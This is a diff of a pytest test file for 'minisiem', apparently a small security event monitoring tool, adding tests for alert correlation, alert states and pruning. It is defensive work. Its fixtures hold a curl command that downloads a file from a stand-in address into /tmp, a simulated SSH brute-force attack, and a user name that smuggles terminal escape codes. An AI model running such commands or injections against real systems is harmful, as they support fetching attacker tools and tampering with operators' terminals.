@@ -12,7 +12,7 @@ from datetime import UTC, datetime
 from pathlib import Path
 
 import pytest
-from samples import demo
+from samples import attack, demo
 
 from minisiem import cli
 from minisiem.cli import main
@@ -130,6 +130,13 @@ def test_the_output_is_harmless_for_a_terminal(full, capsys):
         (["serve", "--tls-cert", "x", "--tls-key", "x"], "cannot use the certificate: No such"),
         (["serve", "--tls-cert", __file__, "--tls-key", __file__], "cannot use the certificate"),
         (["serve", "--per-minute", "0"], "whole number"),
+        (["alert"], "action"),
+        (["alert", "update"], "RULE"),
+        (["alert", "list", "--limit", "0"], "whole number"),
+        (["alert", "show"], "ALERT"),
+        (["alert", "show", "0"], "whole number"),
+        (["alert", "show", str(2**63)], "whole number"),
+        (["alert", "set", "1", "clsoed"], "invalid choice: 'clsoed'"),
         ([], "command"),
     ],
 )
@@ -145,7 +152,15 @@ def test_wrong_usage(full, capsys, arguments, why):
 
 @pytest.mark.parametrize(
     "command",
-    [["search"], ["prune", "--days", "1"], ["health"], ["key", "list"], ["key", "revoke", "a"]],
+    [
+        ["search"],
+        ["prune", "--days", "1"],
+        ["health"],
+        ["key", "list"],
+        ["key", "revoke", "a"],
+        ["alert", "update", "x"],
+        ["alert", "list"],
+    ],
 )
 def test_other_commands_do_not_create_a_database(db, capsys, command):
     assert main([*command, "--db", db]) == 3
@@ -454,8 +469,10 @@ def bad_rule(tmp_path):
 def test_check_rules(bad_rule, capsys):
     assert main(["check-rules", RULES]) == 0
     out, err = capsys.readouterr()
-    assert out.splitlines()[0].split() == ["LEVEL", "ATT&CK", "RULE"]
-    assert "low            T1110                Failed SSH login" in out.splitlines()
+    assert out.splitlines()[0].split() == ["LEVEL", "ATT&CK", "ALERT", "RULE"]
+    # A failed login alone is no alert, because it is a part of a correlation.
+    assert "low            T1110                no     Failed SSH login" in out.splitlines()
+    assert "high           T1110.001 T1078      yes    SSH login after many failed ones" in out
     assert err == f"minisiem: rules that can be used: {COUNT}\n"
 
     assert main(["check-rules", RULES, bad_rule]) == 1
@@ -516,7 +533,7 @@ def test_somebody_breaks_a_rule(two_rules, capsys):
     capsys.readouterr()
     out, err = failed(capsys, two_rules)
     assert "FAILED       4         5  Failed SSH login" in out.splitlines()
-    assert err[1].startswith("'ssh_failed_login.tests.jsonl': line 7: the rule finds this event: ")
+    assert err[1].startswith("'ssh_failed_login.tests.jsonl': line 7: the rule finds this: ")
 
 
 def test_somebody_deletes_a_rule(two_rules, capsys):
@@ -552,22 +569,24 @@ def test_detect(full, capsys):
     assert main(["detect", RULES, "--db", full]) == 0
     out, err = capsys.readouterr()
     found = [json.loads(line) for line in out.splitlines()]
-    assert [each["event_id"] for each in found] == [1, 2, 3, 4, 6]
-    assert found[4]["rule"] == {
+    assert [each["event_id"] for each in found] == [1, 2, 3, 4, 5, 6]
+    assert found[5]["rule"] == {
         "id": "1bf947ab-8ef0-4c7a-943b-f08268dbc6aa",
         "title": "Download to a folder for temporary files",
         "level": "medium",
         "techniques": ["T1105"],
     }
-    assert found[4]["event"]["user.name"] == "deploy"
-    assert err.splitlines()[-1] == "minisiem: events checked: 8, matches: 5"
+    assert found[5]["event"]["user.name"] == "deploy"
+    # It must say that a part of the rules does nothing here.
+    unused = "minisiem: correlations that are not used here, but only in 'alert update': 3"
+    assert err.splitlines()[-2:] == [unused, "minisiem: events checked: 8, matches: 6"]
 
 
 def test_detect_with_a_bad_rule(full, bad_rule, capsys):
     # The good rules still work, but nobody can believe that everything is fine.
     assert main(["detect", bad_rule, RULES, "--db", full]) == 1
     out, err = capsys.readouterr()
-    assert len(out.splitlines()) == 5
+    assert len(out.splitlines()) == 6
     assert "rules that are NOT used: 1" in err
 
     assert main(["detect", bad_rule, "--db", full]) == 1
@@ -594,6 +613,155 @@ def test_detect_without_a_database(db, capsys):
     assert not os.path.exists(db)
 
 
+# --- alerts
+
+
+@pytest.fixture
+def attacked(db, tmp_path, capsys):
+    """A database with an attack, and its alerts: 1 many attempts, 2 many users, 3 a login."""
+    path = tmp_path / "attack.jsonl"
+    path.write_text("".join(line + "\n" for line in attack()))
+    assert main(["add", str(path), "--db", db]) == 0
+    assert main(["alert", "update", RULES, "--db", db]) == 0
+    capsys.readouterr()
+    return db
+
+
+def test_alert_update(db, tmp_path, capsys):
+    path = tmp_path / "attack.jsonl"
+    path.write_text("".join(line + "\n" for line in attack()))
+    main(["add", str(path), "--db", db])
+    capsys.readouterr()
+    assert main(["alert", "update", RULES, "--db", db]) == 0
+    out, err = capsys.readouterr()
+    found = [json.loads(line) for line in out.splitlines()]
+    assert [(each["level"], each["events"], each["state"]) for each in found] == [
+        ("medium", 200, "open"),
+        ("medium", 200, "open"),
+        ("high", 197, "open"),
+    ]
+    assert {each["subject"]["source.ip"] for each in found} == {"203.0.113.50"}
+    assert err.splitlines()[1:] == [
+        "minisiem: events checked: 204, alerts with new events: 3",
+        "minisiem: alerts that are new or open again: 3",
+    ]
+    # Nothing is new, so nobody gets a second message.
+    assert main(["alert", "update", RULES, "--db", db]) == 0
+    out, err = capsys.readouterr()
+    assert out == "" and "events checked: 0, alerts with new events: 0" in err
+
+
+def test_alert_update_with_a_bad_rule(full, bad_rule, capsys):
+    assert main(["alert", "update", bad_rule, RULES, "--db", full]) == 1
+    out, err = capsys.readouterr()
+    assert "rules that are NOT used: 1" in err and len(out.splitlines()) == 1
+    assert main(["alert", "update", bad_rule, "--db", full]) == 1
+    out, err = capsys.readouterr()
+    assert out == "" and "events checked" not in err
+
+
+def test_nobody_has_ever_looked(full, capsys):
+    # "No alerts" would sound as if everything is fine.
+    for command in (["list"], ["show", "1"], ["set", "1", "acknowledged"]):
+        assert main(["alert", *command, "--db", full]) == 1
+        out, err = capsys.readouterr()
+        assert (out, err) == ("", "minisiem: 'alert update' was never used with this database\n")
+
+
+def test_alert_list(attacked, log, capsys):
+    assert main(["alert", "list", "--db", attacked]) == 1  # because an alert is open
+    out, err = capsys.readouterr()
+    lines = [line.split()[:4] for line in out.splitlines()]
+    assert lines == [
+        ["ALERT", "STATE", "LEVEL", "EVENTS"],
+        ["3", "open", "high", "197"],
+        ["2", "open", "medium", "200"],
+        ["1", "open", "medium", "200"],
+    ]
+    what = 'SSH login after many failed ones {"source.ip": "203.0.113.50"}'
+    assert out.splitlines()[1].endswith(f"2026-12-30 08:19:01   {what}")
+    assert err.endswith("(UTC). Newer events: 0\n")
+
+    main(["add", log, "--db", attacked])
+    capsys.readouterr()
+    assert main(["alert", "list", "--limit", "1", "--db", attacked]) == 1
+    out, err = capsys.readouterr()
+    assert len(out.splitlines()) == 2
+    assert "Newer events: 8" in err
+    assert err.endswith("minisiem: alerts that are not shown: 2. Use --limit\n")
+
+
+def test_alert_states(attacked, capsys):
+    def alert(*arguments):
+        code = main(["alert", *arguments, "--db", attacked])
+        out, err = capsys.readouterr()
+        return code, out.splitlines(), err.replace("minisiem: ", "").splitlines()
+
+    code, _, [message] = alert("set", "3", "acknowledged")
+    assert code == 0
+    assert message.startswith("alert 3 with 197 events is acknowledged: SSH login after many")
+    assert alert("set", "3", "acknowledged") == (2, [], ["alert 3 is already acknowledged"])
+    assert alert("set", "2", "closed") == (2, [], ["a closed alert needs a reason"])
+    assert alert("set", "9", "open") == (2, [], ["there is no alert 9"])
+    assert alert("show", "9") == (2, [], ["there is no alert 9"])
+    assert alert("list")[0] == 1
+    for number in ("1", "2"):
+        assert alert("set", number, "closed", "--why", "a part\x1b[2J of 3")[0] == 0
+    # Somebody works on the last one, so nothing is open.
+    code, out, _ = alert("list")
+    assert (code, len(out)) == (0, 2)
+    code, out, _ = alert("list", "--all")
+    assert (code, len(out)) == (0, 4)
+
+    code, out, err = alert("show", "1")
+    assert code == 0
+    events = [json.loads(line) for line in out]
+    assert [each["event_id"] for each in events] == list(range(3, 203))
+    assert events[0]["event"]["user.name"] == "root"
+    assert err[0] == (
+        'alert 1, medium: Many failed SSH logins from one address {"source.ip": "203.0.113.50"}'
+    )
+    assert [line[20:] for line in err[1:3]] == ["open: 'new'", r"closed: 'a part\x1b[2J of 3'"]
+    assert err[3:] == ["events: 200, from 2026-12-30 08:15:40 to 2026-12-30 08:18:59"]
+
+
+def test_a_user_name_from_an_attacker(db, tmp_path, capsys):
+    event = {
+        "@timestamp": "2026-12-30T08:00:00Z",
+        "event.category": "process",
+        "event.type": "start",
+        "process.command_line": "curl -o /tmp/x http://203.0.113.9/x",
+        "user.name": "\x1b[2J\n    9  closed" + "x" * 5000,
+    }
+    path = tmp_path / "evil.jsonl"
+    path.write_text(json.dumps(event))
+    main(["add", str(path), "--db", db])
+    main(["alert", "update", RULES, "--db", db])
+    capsys.readouterr()
+    main(["alert", "list", "--db", db])
+    main(["alert", "show", "1", "--db", db])
+    main(["alert", "set", "1", "acknowledged", "--db", db])
+    out, err = capsys.readouterr()
+    assert (out + err).isascii() and "\x1b" not in out + err
+    first = out.splitlines()[1]
+    assert first.endswith("xxx...") and len(first) < 350
+
+
+def test_prune_and_alerts(attacked, capsys, monkeypatch):
+    main(["alert", "set", "1", "closed", "--why", "done", "--db", attacked])
+    monkeypatch.setattr(cli, "now", lambda: datetime(2036, 1, 1, tzinfo=UTC))
+    capsys.readouterr()
+    assert main(["prune", "--days", "30", "--db", attacked]) == 0
+    assert capsys.readouterr().err.splitlines() == [
+        "minisiem: 1 closed alerts deleted",
+        "minisiem: 2 alerts of this age are not closed, so they stay, with their names",
+        "minisiem: 204 events deleted",
+    ]
+    assert main(["alert", "show", "2", "--db", attacked]) == 0
+    out, err = capsys.readouterr()
+    assert out == "" and "events that 'prune' has deleted: 200" in err
+
+
 def run(*arguments, **options):
     command = [sys.executable, "-m", "minisiem", *arguments]
     return subprocess.run(command, capture_output=True, text=True, **options)  # noqa: S603
@@ -607,15 +775,26 @@ def test_as_a_real_program(db, log):
     assert run("--version").stdout.strip() == "0.1.0"
 
 
-@pytest.mark.parametrize("command", [["search", "--limit", "1000"], ["detect", RULES]])
+@pytest.mark.parametrize(
+    "command",
+    [
+        ["search", "--limit", "1000"],
+        ["detect", RULES],
+        ["alert", "update", RULES],
+        ["alert", "show", "1"],
+    ],
+)
 @pytest.mark.parametrize("events", [1, 1000])  # less and more than the buffer of Python
 def test_a_reader_that_stops_early(db, tmp_path, monkeypatch, events, command):
     monkeypatch.delenv("PYTHONUNBUFFERED", raising=False)
     many = tmp_path / "many.jsonl"
     event = {"@timestamp": "2026-12-30T08:00:00Z", "message": "x" * 1000}
-    line = json.dumps({**event, "event.module": "sshd", "event.outcome": "failure"})
+    start = {"event.category": "process", "event.type": "start"}
+    line = json.dumps({**event, **start, "process.command_line": "curl -o /tmp/x"})
     many.write_text((line + "\n") * events)
     main(["add", str(many), "--db", db])
+    if "show" in command:
+        main(["alert", "update", RULES, "--db", db])
     read_end, write_end = os.pipe()
     os.close(read_end)  # as after "| head", when head has seen enough
     program = [sys.executable, "-m", "minisiem", *command, "--db", db]
